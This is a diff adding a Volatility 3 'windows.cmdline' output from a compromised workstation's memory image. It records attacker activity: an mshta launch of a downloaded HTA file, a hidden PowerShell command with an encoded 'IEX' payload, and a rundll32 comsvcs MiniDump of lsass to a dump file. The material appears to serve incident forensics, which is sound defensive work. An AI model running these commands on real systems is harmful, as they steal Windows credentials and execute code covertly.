@@ -1,0 +1,11 @@
+Volatility 3 Framework 2.7.0   plugin: windows.cmdline.CmdLine
+Memory image: WS-FIN04-memory.raw   (captured 2026-11-18 09:47:30 UTC)
+
+PID    Process          Args
+3344   explorer.exe     C:\Windows\explorer.exe
+2104   chrome.exe       "C:\Program Files\Google\Chrome\Application\chrome.exe"
+4120   mshta.exe        mshta.exe "C:\Users\j.reyes\Downloads\update.hta"
+5008   powershell.exe   powershell -nop -w hidden -ep bypass -enc SQBFAFgAIAAoAGMAbwBsAGwAZQBjAHQAKQA=
+5112   rundll32.exe     rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\ProgramData\lsass.dmp full
+
+Note: the -enc blob on PID 5008 base64-decodes (UTF-16LE) to:  IEX (collect)
